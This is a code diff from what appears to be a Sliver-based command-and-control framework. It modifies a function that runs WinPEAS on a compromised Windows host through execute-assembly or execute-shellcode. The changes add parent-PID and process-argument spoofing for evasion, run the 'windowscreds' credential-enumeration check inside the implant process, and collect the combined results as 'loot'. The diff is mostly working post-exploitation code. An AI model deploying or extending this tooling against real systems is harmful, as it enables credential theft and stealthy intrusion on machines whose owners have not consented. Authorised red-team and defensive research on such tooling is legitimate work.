@@ -9,7 +9,11 @@ via python_module command type: collection.collect_ps_history, etc.
 import os
 from pathlib import Path
 
-from .base import BaseOperation, save_loot_file, extract_download_data
+from .base import (
+    BaseOperation, save_loot_file, extract_download_data,
+    execute_assembly_inprocess, execute_assembly_sacrificial,
+    resolve_ppid, parse_process_params,
+)
 from .armory import get_script_path
 
 COLLECT_EXTENSIONS = {
@@ -243,19 +247,71 @@ async def collect_root_listing(op_id: str, session_id: str, params: dict):
         op.log(f"Root listing failed: {e}", level="warn")
 
 
+# All WinPEAS check names — used when the user leaves arguments empty.
+WINPEAS_ALL_CHECKS = [
+    "domain", "systeminfo", "eventsinfo", "userinfo", "processinfo",
+    "servicesinfo", "applicationsinfo", "networkinfo",
+    "activedirectoryinfo", "cloudinfo", "windowscreds",
+    "registryinfo", "browserinfo", "filesinfo",
+]
+
+# Checks that crash in a sacrificial process (CredEnumerate / Windows Vault)
+# and must be run via --in-process in a separate invocation.
+_INPROCESS_ONLY_CHECKS = {"windowscreds"}
+
+# WinPEAS header/footer patterns used to deduplicate when combining output
+# from the main run and the separate in-process run.
+_WINPEAS_HEADER_END = "Creating files/directories list for search..."
+_WINPEAS_FOOTER_START = (
+    "       /----------------------------------------------"
+    "-----------------------------------\\"
+)
+
+
+def _strip_winpeas_header(output: str) -> str:
+    """Remove everything up to and including the header end marker."""
+    idx = output.find(_WINPEAS_HEADER_END)
+    if idx == -1:
+        return output
+    newline = output.find("\n", idx)
+    if newline == -1:
+        return ""
+    return output[newline + 1:]
+
+
+def _strip_winpeas_footer(output: str) -> str:
+    """Remove the trailing PEASS banner footer."""
+    idx = output.rfind(_WINPEAS_FOOTER_START)
+    if idx == -1:
+        return output
+    return output[:idx]
+
+
 async def run_winpeas(op_id: str, session_id: str, params: dict):
     """Execute WinPEAS via execute-assembly or execute-shellcode.
 
+    The ``windowscreds`` check crashes in a sacrificial process (it calls
+    CredEnumerate which kills the spawned notepad.exe), so it is
+    automatically split out and run via ``--in-process``.  All other
+    checks run together in one normal execute-assembly call (sacrificial
+    process).  If both are needed, the outputs are combined into one loot
+    entry with duplicate headers/footers stripped.
+
     Parameters (from action template):
         exec_method: "execute-assembly" or "execute-shellcode"
-        arguments: Space-separated WinPEAS arguments (e.g. "all")
+        arguments: Space-separated WinPEAS arguments (e.g. "windowscreds filesinfo browserinfo quiet").
+                   If empty, all checks are run.
+        fileanalysis: If truthy, run a separate pass with "fileanalysis searchpf" (30min timeout)
         filepath: Full path to the WinPEAS binary/shellcode on the operator machine
     """
     op = BaseOperation(op_id, session_id, action_id=params.get("_action_id"))
     session = await op.get_session()
 
     exec_method = params.get("exec_method", "execute-assembly")
-    arguments = params.get("arguments", "all").strip()
+    raw_arguments = params.get("arguments", "").strip()
+    fileanalysis = params.get("fileanalysis", False)
+    if isinstance(fileanalysis, str):
+        fileanalysis = fileanalysis.lower() not in ("false", "0", "off", "")
     filepath = params.get("filepath", "").strip()
 
     # Resolve binary path
@@ -271,46 +327,161 @@ async def run_winpeas(op_id: str, session_id: str, params: dict):
     agent_data = winpeas_path.read_bytes()
     op.log(f"Loaded WinPEAS ({len(agent_data)} bytes) from {winpeas_path.name}")
 
-    try:
-        if exec_method == "execute-assembly":
-            op.log(f"[*] execute-assembly -- {winpeas_path.name} {arguments}")
-            result = await session.execute_assembly(
-                assembly=agent_data,
-                arguments=arguments,
-                process="",
-                is_dll=False,
-                arch="x64",
-                class_name="",
-                method="",
-                app_domain="",
-            )
-            output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+    # Parse process spoofing parameters
+    proc = parse_process_params(params)
+    ppid = await resolve_ppid(session, proc["ppid"])
+    proc_args_str = " ".join(proc["process_args"])
+    op.log(f"Process config: {proc['process']} {proc_args_str} (PPID: {proc['ppid']} -> {ppid or 'none'})")
 
-        elif exec_method == "execute-shellcode":
-            op.log(f"[*] execute-shellcode -- {winpeas_path.name}")
-            await session.execute_shellcode(
-                data=agent_data,
-                rwx=False,
-                pid=0,
-            )
+    # --- execute-shellcode path: single fire-and-forget ---
+    if exec_method == "execute-shellcode":
+        op.log(f"[*] execute-shellcode -- {winpeas_path.name}")
+        try:
+            await session.execute_shellcode(data=agent_data, rwx=False, pid=0)
             op.log("WinPEAS launched via execute-shellcode (output not captured)")
-            return
+        except Exception as e:
+            op.log(f"execute-shellcode failed: {e}", level="error")
+        return
 
-        else:
-            op.log(f"Unknown execution method: {exec_method}", level="error")
-            return
+    if exec_method != "execute-assembly":
+        op.log(f"Unknown execution method: {exec_method}", level="error")
+        return
 
-        if output:
-            local = save_loot_file(op.op_id, op.session_id, "winpeas_output.txt", output.encode())
-            op.store_loot(
-                "enumeration",
-                "WinPEAS Results",
-                file_path=local,
-                description="WinPEAS enumeration output",
-                size_bytes=len(output),
+    # --- execute-assembly path ---
+    # Parse requested checks; if empty, run everything.
+    requested = [a for a in raw_arguments.split() if a.lower() != "quiet"]
+    if not requested:
+        requested = list(WINPEAS_ALL_CHECKS)
+
+    # Split into normal checks and in-process-only checks
+    normal_checks = [c for c in requested if c.lower() not in _INPROCESS_ONLY_CHECKS]
+    inproc_checks = [c for c in requested if c.lower() in _INPROCESS_ONLY_CHECKS]
+
+    outputs = []
+
+    # 1) Run normal checks together in one execute-assembly call (sacrificial process)
+    if normal_checks:
+        normal_args = " ".join(normal_checks) + " quiet"
+        await _run_winpeas_pass(
+            op, session, agent_data, winpeas_path.name, normal_args,
+            timeout=600, label="main", outputs=outputs, in_process=False,
+            process=proc["process"], ppid=ppid, process_args=proc["process_args"],
+        )
+
+    # 2) Run in-process-only checks separately via --in-process (windowscreds etc.)
+    if inproc_checks:
+        inproc_args = " ".join(inproc_checks) + " quiet"
+        await _run_winpeas_pass(
+            op, session, agent_data, winpeas_path.name, inproc_args,
+            timeout=600, label="in-process", outputs=outputs, in_process=True,
+            process=proc["process"], ppid=ppid, process_args=proc["process_args"],
+        )
+
+    # --- Combine outputs into a single loot entry ---
+    if outputs:
+        combined = _combine_winpeas_outputs(outputs)
+        all_checks = " ".join(requested)
+        local = save_loot_file(op.op_id, op.session_id, "winpeas_output.txt", combined.encode())
+        op.store_loot(
+            "enumeration",
+            "WinPEAS Results",
+            file_path=local,
+            description=f"WinPEAS enumeration output ({all_checks})",
+            size_bytes=len(combined),
+        )
+        op.log(f"WinPEAS Results collected ({len(combined)} bytes)")
+    else:
+        op.log("WinPEAS produced no output", level="warn")
+
+    # --- Optional file analysis pass (separate, 30min timeout) ---
+    if fileanalysis:
+        op.log("Starting file analysis pass (30min timeout)...")
+        try:
+            op.log(f"[*] execute-assembly --in-process -- {winpeas_path.name} fileanalysis searchpf quiet")
+            result = await execute_assembly_inprocess(
+                session, assembly=agent_data,
+                arguments="fileanalysis searchpf quiet",
+                timeout=1800,
+                process=proc["process"], ppid=ppid, process_args=proc["process_args"],
             )
-            op.log(f"WinPEAS output collected ({len(output)} bytes)")
+            fa_output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+            if fa_output:
+                fa_output = _strip_winpeas_header(fa_output)
+                fa_output = _strip_winpeas_footer(fa_output)
+                local = save_loot_file(op.op_id, op.session_id, "winpeas_fileanalysis.txt", fa_output.encode())
+                op.store_loot(
+                    "enumeration",
+                    "WinPEAS File Analysis",
+                    file_path=local,
+                    description="WinPEAS file analysis output",
+                    size_bytes=len(fa_output),
+                )
+                op.log(f"WinPEAS File Analysis collected ({len(fa_output)} bytes)")
+            else:
+                op.log("WinPEAS File Analysis produced no output", level="warn")
+        except Exception as e:
+            op.log(f"WinPEAS File Analysis failed: {e}", level="error")
+
+
+async def _run_winpeas_pass(
+    op, session, agent_data: bytes, binary_name: str,
+    arguments: str, timeout: int, label: str, outputs: list,
+    in_process: bool = False,
+    process: str = "", ppid: int = 0, process_args: list[str] = None,
+):
+    """Run a single WinPEAS execute-assembly pass.
+
+    Args:
+        in_process: If True, use --in-process (runs inside the implant).
+                    If False, use a sacrificial process (default Sliver behavior).
+        process: Sacrificial process path.
+        ppid: Parent PID to spoof.
+        process_args: Arguments for the sacrificial process.
+    """
+    try:
+        if in_process:
+            op.log(f"[*] execute-assembly --in-process -- {binary_name} {arguments}")
+            result = await execute_assembly_inprocess(
+                session, assembly=agent_data, arguments=arguments, timeout=timeout,
+                process=process, ppid=ppid, process_args=process_args,
+            )
         else:
-            op.log("WinPEAS produced no output", level="warn")
+            op.log(f"[*] execute-assembly -- {binary_name} {arguments}")
+            result = await execute_assembly_sacrificial(
+                session, assembly=agent_data, arguments=arguments, timeout=timeout,
+                process=process, ppid=ppid, process_args=process_args,
+            )
+        output = result.Output.decode("utf-8", errors="replace") if result.Output else ""
+        if output:
+            outputs.append(output)
+            op.log(f"WinPEAS {label} pass collected ({len(output)} bytes)")
+        else:
+            op.log(f"WinPEAS {label} pass produced no output", level="warn")
     except Exception as e:
-        op.log(f"WinPEAS execution failed: {e}", level="error")
+        op.log(f"WinPEAS {label} pass failed: {e}", level="error")
+
+
+def _combine_winpeas_outputs(outputs: list[str]) -> str:
+    """Combine multiple WinPEAS outputs into one.
+
+    Keeps the header from the first output and the footer from the last,
+    stripping duplicates from intermediate outputs.
+    """
+    if len(outputs) == 1:
+        return outputs[0]
+
+    parts = []
+    for i, output in enumerate(outputs):
+        if i == 0:
+            # First: keep header, strip footer
+            parts.append(_strip_winpeas_footer(output))
+        elif i == len(outputs) - 1:
+            # Last: strip header, keep footer
+            parts.append(_strip_winpeas_header(output))
+        else:
+            # Middle: strip both
+            stripped = _strip_winpeas_header(output)
+            stripped = _strip_winpeas_footer(stripped)
+            parts.append(stripped)
+
+    return "\n".join(parts)
